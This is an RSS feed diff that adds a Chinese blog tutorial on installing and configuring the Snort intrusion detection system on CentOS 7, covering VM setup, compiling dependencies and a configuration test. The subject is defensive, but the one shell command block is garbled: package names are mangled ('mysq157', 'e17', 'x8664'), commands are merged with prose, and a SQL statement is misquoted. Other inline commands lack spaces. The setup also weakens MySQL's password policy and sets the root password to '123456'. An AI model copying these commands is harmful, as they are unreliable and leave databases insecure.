@@ -12,8 +12,1080 @@
     <generator>Hugo -- 0.160.1</generator>
     <language>zh-cn</language>
     <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
-    <lastBuildDate>Tue, 01 Dec 2026 09:00:00 +0800</lastBuildDate>
+    <lastBuildDate>Wed, 02 Dec 2026 09:00:00 +0800</lastBuildDate>
     <atom:link href="https://yuexuan521.github.io/zh/post/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>基于 CentOS 7 的 Snort 入侵检测系统配置与实验</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%9F%BA%E4%BA%8Ecentos-7%E7%9A%84snort%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E7%B3%BB%E7%BB%9F%E9%85%8D%E7%BD%AE%E4%B8%8E%E5%AE%9E%E9%AA%8C/</link>
+      <pubDate>Wed, 02 Dec 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%9F%BA%E4%BA%8Ecentos-7%E7%9A%84snort%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E7%B3%BB%E7%BB%9F%E9%85%8D%E7%BD%AE%E4%B8%8E%E5%AE%9E%E9%AA%8C/</guid>
+      <description>在 CentOS 7 上完成 Snort 的安装、配置、规则管理与入侵检测验证，形成一套可复用的实验环境。</description>
+      <content:encoded><![CDATA[<h2 id="一snort基础环境安装配置">一、Snort基础环境安装配置</h2><h3 id="任务1准备实验环境">任务1：准备实验环境</h3><ul>
+<li>设置CentOS 7虚拟机或物理服务器。</li>
+</ul>
+<p>准备CentOS 7的映像文件</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-499bbd504e1e.webp">
+        <img src="/images/ids/ids-499bbd504e1e.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1035" height="93"/>
+    </a>
+</div>
+</p>
+<p>打开VMware，点击创建虚拟机（选择自定义安装）</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-7a7daaec4aa1.webp">
+        <img src="/images/ids/ids-7a7daaec4aa1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 2"
+             
+             loading="lazy" decoding="async" width="706" height="664"/>
+    </a>
+</div>
+</p>
+<p>默认下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-29dbe6618eb8.webp">
+        <img src="/images/ids/ids-29dbe6618eb8.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 3"
+             
+             loading="lazy" decoding="async" width="700" height="658"/>
+    </a>
+</div>
+</p>
+<p>选择“稍后安装操作系统”，然后点击下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-84dde54da1ca.webp">
+        <img src="/images/ids/ids-84dde54da1ca.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 4"
+             
+             loading="lazy" decoding="async" width="697" height="661"/>
+    </a>
+</div>
+</p>
+<p>操作系统选择Linux，版本选择“CentOS 7 64位”，点击下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6f7fd0ef70b0.webp">
+        <img src="/images/ids/ids-6f7fd0ef70b0.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 5"
+             
+             loading="lazy" decoding="async" width="708" height="664"/>
+    </a>
+</div>
+</p>
+<p>设置虚拟机名称，选择安装位置，点击下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1df85f973cb3.webp">
+        <img src="/images/ids/ids-1df85f973cb3.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 6"
+             
+             loading="lazy" decoding="async" width="702" height="664"/>
+    </a>
+</div>
+</p>
+<p>选择分配处理器和内核数量</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-2973fbd44126.webp">
+        <img src="/images/ids/ids-2973fbd44126.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 7"
+             
+             loading="lazy" decoding="async" width="702" height="658"/>
+    </a>
+</div>
+</p>
+<p>选择分配内存</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-0d6c2f5e6970.webp">
+        <img src="/images/ids/ids-0d6c2f5e6970.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 8"
+             
+             loading="lazy" decoding="async" width="699" height="661"/>
+    </a>
+</div>
+</p>
+<p>选择NAT，下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-dbc285571c39.webp">
+        <img src="/images/ids/ids-dbc285571c39.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 9"
+             
+             loading="lazy" decoding="async" width="703" height="664"/>
+    </a>
+</div>
+</p>
+<p>默认下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ac6c9e7069e1.webp">
+        <img src="/images/ids/ids-ac6c9e7069e1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 10"
+             
+             loading="lazy" decoding="async" width="703" height="664"/>
+    </a>
+</div>
+</p>
+<p>默认下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-47320e3baa0d.webp">
+        <img src="/images/ids/ids-47320e3baa0d.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 11"
+             
+             loading="lazy" decoding="async" width="705" height="661"/>
+    </a>
+</div>
+</p>
+<p>创建新虚拟硬盘，下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8f013680ef7b.webp">
+        <img src="/images/ids/ids-8f013680ef7b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 12"
+             
+             loading="lazy" decoding="async" width="697" height="666"/>
+    </a>
+</div>
+</p>
+<p>选择磁盘容量，下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f4f929b7f692.webp">
+        <img src="/images/ids/ids-f4f929b7f692.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 13"
+             
+             loading="lazy" decoding="async" width="703" height="658"/>
+    </a>
+</div>
+</p>
+<p>默认下一步</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-b3c7d3fa0045.webp">
+        <img src="/images/ids/ids-b3c7d3fa0045.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 14"
+             
+             loading="lazy" decoding="async" width="702" height="657"/>
+    </a>
+</div>
+</p>
+<p>点击完成</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-356c880451cc.webp">
+        <img src="/images/ids/ids-356c880451cc.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 15"
+             
+             loading="lazy" decoding="async" width="706" height="664"/>
+    </a>
+</div>
+</p>
+<p>编辑虚拟机配置，选择硬件下的CD/DVD，选择使用ISO映像文件，选择CentOS 7映像文件，点击确定。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-cfdd7d730251.webp">
+        <img src="/images/ids/ids-cfdd7d730251.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 16"
+             
+             loading="lazy" decoding="async" width="1036" height="481"/>
+    </a>
+</div>
+</p>
+<p>开启虚拟机， 选择第一个选项“Install CentOS 7”，然后enter回车</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c7f96bd70f6d.webp">
+        <img src="/images/ids/ids-c7f96bd70f6d.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 17"
+             
+             loading="lazy" decoding="async" width="714" height="400"/>
+    </a>
+</div>
+</p>
+<p>等待，来到以下界面，选择语言为中文，点击继续</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-39847ebce71b.webp">
+        <img src="/images/ids/ids-39847ebce71b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 18"
+             
+             loading="lazy" decoding="async" width="786" height="595"/>
+    </a>
+</div>
+</p>
+<p>进入软件安装，选择带图形界面的，并且选择默认配备开发工具，设置好后点击完成</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-9a2ced026c5e.webp">
+        <img src="/images/ids/ids-9a2ced026c5e.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 19"
+             
+             loading="lazy" decoding="async" width="792" height="598"/>
+    </a>
+</div>
+</p>
+<p>进入“安装位置”，选择“我要配置分区”，点击完成</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-97d27686810b.webp">
+        <img src="/images/ids/ids-97d27686810b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 20"
+             
+             loading="lazy" decoding="async" width="787" height="592"/>
+    </a>
+</div>
+</p>
+<p>设置/boot、/swap、/分区，容量如下：</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-549cadc15a74.webp">
+        <img src="/images/ids/ids-549cadc15a74.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 21"
+             
+             loading="lazy" decoding="async" width="795" height="601"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1562c9482a2a.webp">
+        <img src="/images/ids/ids-1562c9482a2a.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 22"
+             
+             loading="lazy" decoding="async" width="799" height="601"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e8cb0de8b317.webp">
+        <img src="/images/ids/ids-e8cb0de8b317.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 23"
+             
+             loading="lazy" decoding="async" width="795" height="595"/>
+    </a>
+</div>
+</p>
+<p>都设置好后点击完成，选择接受更改</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-70c6d55bae40.webp">
+        <img src="/images/ids/ids-70c6d55bae40.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 24"
+             
+             loading="lazy" decoding="async" width="802" height="601"/>
+    </a>
+</div>
+</p>
+<p>进入“网络和主机名”， 打开网络，设置一个主机名，点击完成</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-0755a32e3eb4.webp">
+        <img src="/images/ids/ids-0755a32e3eb4.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 25"
+             
+             loading="lazy" decoding="async" width="789" height="556"/>
+    </a>
+</div>
+</p>
+<p>都设置好后点击开始安装，设置root密码</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a595ab93ae11.webp">
+        <img src="/images/ids/ids-a595ab93ae11.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 26"
+             
+             loading="lazy" decoding="async" width="799" height="561"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-d25381609e24.webp">
+        <img src="/images/ids/ids-d25381609e24.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 27"
+             
+             loading="lazy" decoding="async" width="799" height="562"/>
+    </a>
+</div>
+</p>
+<p>等待安装成功吧</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c6a496beb9cf.webp">
+        <img src="/images/ids/ids-c6a496beb9cf.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 28"
+             
+             loading="lazy" decoding="async" width="792" height="559"/>
+    </a>
+</div>
+</p>
+<p>也可以用这段时间，创建一个普通用户，万一用得着呢</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-7d5dfc49c9f7.webp">
+        <img src="/images/ids/ids-7d5dfc49c9f7.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 29"
+             
+             loading="lazy" decoding="async" width="796" height="574"/>
+    </a>
+</div>
+</p>
+<p>点击“完成配置”</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1ed58c5c21c0.webp">
+        <img src="/images/ids/ids-1ed58c5c21c0.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 30"
+             
+             loading="lazy" decoding="async" width="799" height="565"/>
+    </a>
+</div>
+</p>
+<p>安装完成后点击重启</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5647524226f0.webp">
+        <img src="/images/ids/ids-5647524226f0.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 31"
+             
+             loading="lazy" decoding="async" width="796" height="561"/>
+    </a>
+</div>
+</p>
+<p>重启后进入以下界面，接受许可，点击完成配置</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8aeb42abefe1.webp">
+        <img src="/images/ids/ids-8aeb42abefe1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 32"
+             
+             loading="lazy" decoding="async" width="1293" height="516"/>
+    </a>
+</div>
+</p>
+<p>来到登录页面，选择未列出，输入root和root的密码，点击登录</p>
+<p>进入桌面，选择语言为中文</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ebb48fd048d9.webp">
+        <img src="/images/ids/ids-ebb48fd048d9.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 33"
+             
+             loading="lazy" decoding="async" width="972" height="715"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5c19d49dc03b.webp">
+        <img src="/images/ids/ids-5c19d49dc03b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 34"
+             
+             loading="lazy" decoding="async" width="964" height="718"/>
+    </a>
+</div>
+</p>
+<p>关闭位置服务 ，跳过在线账号</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e78e4ce9fb01.webp">
+        <img src="/images/ids/ids-e78e4ce9fb01.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 35"
+             
+             loading="lazy" decoding="async" width="964" height="711"/>
+    </a>
+</div>
+</p>
+<p>完成CentOS 7虚拟机安装</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4026714f007a.webp">
+        <img src="/images/ids/ids-4026714f007a.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 36"
+             
+             loading="lazy" decoding="async" width="1440" height="686"/>
+    </a>
+</div>
+</p>
+<ul>
+<li>确保网络接口配置正确，可以访问互联网。</li>
+</ul>
+<p>可以ping通www.baidu.com</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-974c337c251e.webp">
+        <img src="/images/ids/ids-974c337c251e.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 37"
+             
+             loading="lazy" decoding="async" width="721" height="490"/>
+    </a>
+</div>
+</p>
+<p>可以访问百度、Bing页面</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-acc89729d428.webp">
+        <img src="/images/ids/ids-acc89729d428.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 38"
+             
+             loading="lazy" decoding="async" width="1273" height="1036"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c0cfbb72900e.webp">
+        <img src="/images/ids/ids-c0cfbb72900e.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：准备实验环境 配图 39"
+             
+             loading="lazy" decoding="async" width="1269" height="996"/>
+    </a>
+</div>
+</p>
+<h3 id="任务2安装snort">任务2：安装Snort</h3><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="o">-</span><span class="n">y</span> <span class="n">gcc</span> <span class="n">gcc</span><span class="o">-</span><span class="n">c</span><span class="o">++</span> <span class="n">flex</span> <span class="n">bison</span> <span class="n">zlib</span><span class="o">-</span><span class="n">devel</span> <span class="n">libxml2</span> <span class="n">pcre</span><span class="o">*</span> <span class="n">tcpdump</span> <span class="n">git</span> <span class="n">libtool</span> <span class="n">curl</span> <span class="n">man</span> <span class="n">make</span><span class="o">.</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="err">安装</span> <span class="n">php</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="o">-</span><span class="n">y</span> <span class="n">httpd</span> <span class="n">php</span> <span class="n">php</span><span class="o">-</span><span class="n">mysql</span> <span class="n">php</span><span class="o">-</span><span class="n">gd</span> <span class="err">安装</span><span class="n">Mysq1</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">rpm</span> <span class="o">-</span><span class="n">ivh</span> <span class="n">mysq157</span><span class="o">-</span><span class="n">community</span><span class="o">-</span><span class="n">release</span><span class="o">-</span><span class="n">e17</span><span class="o">-</span><span class="mf">7.</span> <span class="n">noarch</span><span class="o">.</span> <span class="n">rpm</span><span class="o">--</span><span class="n">force</span> <span class="o">--</span><span class="n">nodeps</span> <span class="n">yum</span> <span class="n">install</span> <span class="n">mysql</span><span class="o">-</span><span class="n">server</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="n">mysql</span><span class="o">-</span><span class="n">community</span><span class="o">-</span><span class="n">devel</span><span class="o">.</span> <span class="n">x8664</span> <span class="err">开机启动</span> <span class="n">mysq1和</span> <span class="n">apache</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">systemctl</span> <span class="n">enable</span> <span class="n">mysqld</span> <span class="n">systemctl</span> <span class="n">enable</span> <span class="n">httpd</span> <span class="err">为</span><span class="n">mysq1设置密码</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">systemctl</span> <span class="n">start</span> <span class="n">mysqld</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">grep</span> <span class="s2">&#34;password&#34;</span><span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">mysqld</span><span class="o">.</span><span class="n">log</span> <span class="n">set</span> <span class="n">global</span> <span class="n">validate</span> <span class="n">password</span> <span class="n">policy</span><span class="o">=</span><span class="n">LOW</span><span class="p">;</span> <span class="n">set</span> <span class="n">global</span> <span class="n">validate</span> <span class="n">password</span> <span class="n">length</span><span class="o">=</span><span class="mi">6</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">ALTER</span> <span class="n">USER</span> <span class="s1">&#39;root&#39;</span><span class="err">@</span><span class="s1">&#39;localhost IDENTIFIED BY 123456&#39;</span><span class="p">;</span> 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>实验安装snort所需要的软件包都已经放在/root/snort目录下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-41a549d3f2db.webp">
+        <img src="/images/ids/ids-41a549d3f2db.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 40"
+             
+             loading="lazy" decoding="async" width="1102" height="151"/>
+    </a>
+</div>
+</p>
+<p>1.Libdnet</p>
+<p>进入到/root/snort目录下，然后解压libdnet-1.12.tgz，输入命令tar zxf libdnet-1.12.tgz解压，然后进入到libdnet-1.12目录下，再执行./configure &amp;&amp; make &amp;&amp; make install进行安装编译。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5d24f851bda3.webp">
+        <img src="/images/ids/ids-5d24f851bda3.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 41"
+             
+             loading="lazy" decoding="async" width="894" height="178"/>
+    </a>
+</div>
+</p>
+<p>2.Libpcap</p>
+<p>进入/root/snort目录，解压libpcap-1.5.3.tar.gz，并进入libpcap-1.5.3下，执行./configure &amp;&amp; make &amp;&amp; make install，完成libpcap的编译安装。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-2bccf77f6e84.webp">
+        <img src="/images/ids/ids-2bccf77f6e84.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 42"
+             
+             loading="lazy" decoding="async" width="892" height="132"/>
+    </a>
+</div>
+</p>
+<p>3.Daq</p>
+<p>进入/root/snort目录，输入命令tarzxfdaq-2.0.4.tar.gz解压daq-2.0.4.tar.gz文件。使用cd命令切换到daq-2.0.4的目录下。执行命令“./configure”对daq-2.0.4进行配置。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f847aa40fb6d.webp">
+        <img src="/images/ids/ids-f847aa40fb6d.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 43"
+             
+             loading="lazy" decoding="async" width="679" height="112"/>
+    </a>
+</div>
+</p>
+<p>得到如下反馈信息说明，说明正确安装。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-9948444d6db4.webp">
+        <img src="/images/ids/ids-9948444d6db4.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 44"
+             
+             loading="lazy" decoding="async" width="583" height="262"/>
+    </a>
+</div>
+</p>
+<p>执行命令make&amp;&amp;makeinstall进行安装。得到如下信息说明安装成功。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e19410370ef7.webp">
+        <img src="/images/ids/ids-e19410370ef7.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 45"
+             
+             loading="lazy" decoding="async" width="939" height="286"/>
+    </a>
+</div>
+</p>
+<p>4.Snort</p>
+<p>和前面其他软件的安装方法一样，首先进入/root/snort目录，然后解压snort再使用命令cdsnort-2.9.7.0进入snort的目录，执行命令“./configure”对snort-2.9.7.0进行配置。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ace7f7164b36.webp">
+        <img src="/images/ids/ids-ace7f7164b36.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 46"
+             
+             loading="lazy" decoding="async" width="912" height="169"/>
+    </a>
+</div>
+</p>
+<p>配置完成信息如下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-eb68167d674f.webp">
+        <img src="/images/ids/ids-eb68167d674f.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 47"
+             
+             loading="lazy" decoding="async" width="733" height="334"/>
+    </a>
+</div>
+</p>
+<p>自己在编译安装过程中可能会出现问题，可能是依赖包没有安装，安装相应依赖包即可，这里已经提前安装可以直接编译安装。
+5执行命令make&amp;&amp;makeinstall进行安装，安装完成如下图。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-0113b362e90c.webp">
+        <img src="/images/ids/ids-0113b362e90c.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：安装Snort 配图 48"
+             
+             loading="lazy" decoding="async" width="913" height="345"/>
+    </a>
+</div>
+</p>
+<h3 id="任务3配置snort">任务3：配置Snort</h3><p>Snort</p>
+<p>的配置依次执行以下命令，新建一些snort需要的文件夹。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6086f05e6ec0.webp">
+        <img src="/images/ids/ids-6086f05e6ec0.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 49"
+             
+             loading="lazy" decoding="async" width="988" height="175"/>
+    </a>
+</div>
+</p>
+<p>然后再为snort创建一个白名单文件和一个黑名单文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-84ac080102e1.webp">
+        <img src="/images/ids/ids-84ac080102e1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 50"
+             
+             loading="lazy" decoding="async" width="987" height="118"/>
+    </a>
+</div>
+</p>
+<p>并将所需配置文件复制到相应文件夹中。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5b1945803afd.webp">
+        <img src="/images/ids/ids-5b1945803afd.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 51"
+             
+             loading="lazy" decoding="async" width="1345" height="196"/>
+    </a>
+</div>
+</p>
+<p>编辑snort的配置文件，执行命令vim/etc/snort/snort.conf，修改路径变量为放置规则的文件路径。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8e44dfc2e4b5.webp">
+        <img src="/images/ids/ids-8e44dfc2e4b5.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 52"
+             
+             loading="lazy" decoding="async" width="1197" height="543"/>
+    </a>
+</div>
+</p>
+<p>设置log目录configlogdir:/var/log/snort。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-d90328f9426d.webp">
+        <img src="/images/ids/ids-d90328f9426d.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 53"
+             
+             loading="lazy" decoding="async" width="1279" height="355"/>
+    </a>
+</div>
+</p>
+<p>添加配置输出插件outputunified2:filenamesnort.log,limit128，保存退出。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-62f5ae0e1927.webp">
+        <img src="/images/ids/ids-62f5ae0e1927.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 54"
+             
+             loading="lazy" decoding="async" width="1327" height="388"/>
+    </a>
+</div>
+</p>
+<p>解压/root/snort下的rules文件至/etc/snort/下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-45d65c7a364c.webp">
+        <img src="/images/ids/ids-45d65c7a364c.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 55"
+             
+             loading="lazy" decoding="async" width="1110" height="112"/>
+    </a>
+</div>
+</p>
+<p>解压后，将文件sid-msg.map复制到/etc/snort目录下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c0824b626839.webp">
+        <img src="/images/ids/ids-c0824b626839.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务3：配置Snort 配图 56"
+             
+             loading="lazy" decoding="async" width="945" height="82"/>
+    </a>
+</div>
+</p>
+<h3 id="任务4测试snort安装">任务4：测试Snort安装</h3><p>输入命令snort-T-ieth0-c/etc/snort/snort.conf，进行测试。-T参数为测试的意思，-i指定接口，-c指定配置文件。(如果提示失败缺少libsfbpf.so.0依赖，那么先执行命令“ldconfig”，然后再次执行snort的测试命令)。</p>
+<p>得到返回“successful”字样说明，安装及配置成功。</p>
+<h2 id="二snort嗅探与数据包记录器">二、Snort嗅探与数据包记录器</h2><h3 id="任务1学习数据包嗅探">任务1：学习数据包嗅探</h3><ul>
+<li>
+<p>阅读Snort文档，了解如何捕获网络流量。</p>
+<ul>
